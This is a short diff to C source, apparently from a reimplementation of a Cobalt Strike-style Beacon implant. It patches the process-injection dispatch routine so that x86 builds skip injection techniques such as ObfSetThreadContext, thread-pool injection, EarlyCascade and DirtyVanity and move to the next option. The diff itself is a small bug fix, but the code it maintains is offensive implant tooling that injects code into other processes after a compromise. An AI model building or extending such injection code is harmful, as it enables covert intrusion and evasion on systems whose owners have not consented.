@@ -73,6 +73,19 @@ BOOL inject_process_execute(INJECTCONTEXT * context, char * ptr, int offset, voi
 				else if (context->sameArch && inject_via_createuserthread(context->hProcess, (char *)ptr + offset, parameter))
 					return TRUE;
 				break;
+
+			/* 2026-12-12: the techniques only the x64 build carries are KNOWN
+			 * opcodes that are not usable here. Skip them - the official Beacon
+			 * "determines if the option is usable for the current context ...
+			 * moves on to the next option". The default execute chain leads
+			 * with ObfSetThreadContext, so without this an x86 Beacon reported
+			 * "Unknown error 95" after every fork&run job. The bark in default
+			 * stays for opcodes newer than this build. */
+			case PI_EXEC_OBFSETTHREADCONTEXT:
+			case PI_EXEC_TPDIRECT:
+			case PI_EXEC_TPSTARTROUTINESTUB:
+			case PI_EXEC_EARLYCASCADE:
+				break;
 #endif
 
 			/* try NtQueueApcThread against a remote process that is not suspended */
@@ -154,6 +167,12 @@ BOOL inject_process_execute(INJECTCONTEXT * context, char * ptr, int offset, voi
 			case PI_EXEC_NTQUEUEAPCTHREAD_S:
 				if (context->isSuspended && context->sameArch && inject_via_apcthread_targeted(context, (char *)ptr + offset, parameter))
 					return TRUE;
+				break;
+
+			/* 4.12 DirtyVanity is not an execution primitive in this walk: the
+			 * fork&run sites (hotbeef.cpp) try it first and fall back to a
+			 * patsy. A known opcode with nothing to do here. */
+			case PI_EXEC_DIRTYVANITY:
 				break;
 
 			default:
